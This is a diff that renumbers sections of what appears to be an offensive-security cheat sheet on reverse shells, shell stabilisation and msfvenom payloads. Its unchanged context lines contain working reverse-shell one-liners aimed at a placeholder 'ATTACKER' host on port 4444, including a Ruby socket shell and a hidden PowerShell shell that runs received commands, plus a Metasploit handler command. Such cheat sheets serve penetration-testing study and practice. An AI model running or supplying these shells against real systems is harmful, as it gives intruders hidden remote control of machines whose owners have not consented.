@@ -1,8 +1,8 @@
-# 10 — Shells & Payloads — Getting a Stable Shell
+# 09 — Shells & Payloads — Getting a Stable Shell
 
 [← Back to index](README.md)
 
-## 10.1 Reverse Shell One-Liners
+## 09.1 Reverse Shell One-Liners
 
 ```bash
 # Bash
@@ -30,7 +30,7 @@ ruby -rsocket -e 'f=TCPSocket.open("ATTACKER",4444).to_i;exec sprintf("/bin/sh -
 powershell -NoP -NonI -W Hidden -Exec Bypass -c "$c=New-Object Net.Sockets.TCPClient('ATTACKER',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$o=(iex $d 2>&1|Out-String);$sb2=$o+'PS '+(pwd).Path+'> ';$sb=([text.encoding]::ASCII).GetBytes($sb2);$s.Write($sb,0,$sb.Length)}"
 ```
 
-## 10.2 Shell Stabilisation
+## 09.2 Shell Stabilisation
 
 ```bash
 # Python PTY upgrade
@@ -56,7 +56,7 @@ stty rows 50 columns 220
 script /dev/null -c bash
 ```
 
-## 10.3 msfvenom Payloads
+## 09.3 msfvenom Payloads
 
 ```bash
 # Linux reverse shell (ELF)
@@ -84,4 +84,4 @@ msfconsole -q -x 'use exploit/multi/handler; set PAYLOAD linux/x64/shell_reverse
 
 ---
 
-[← Prev: 09 — File Transfers](09-file-transfers.md) | [Next: 11 — Linux Privilege Escalation →](11-linux-privilege-escalation.md)
+[← Prev: 08 — File Transfers](09-file-transfers.md) | [Next: 10 — Linux Privilege Escalation →](11-linux-privilege-escalation.md)
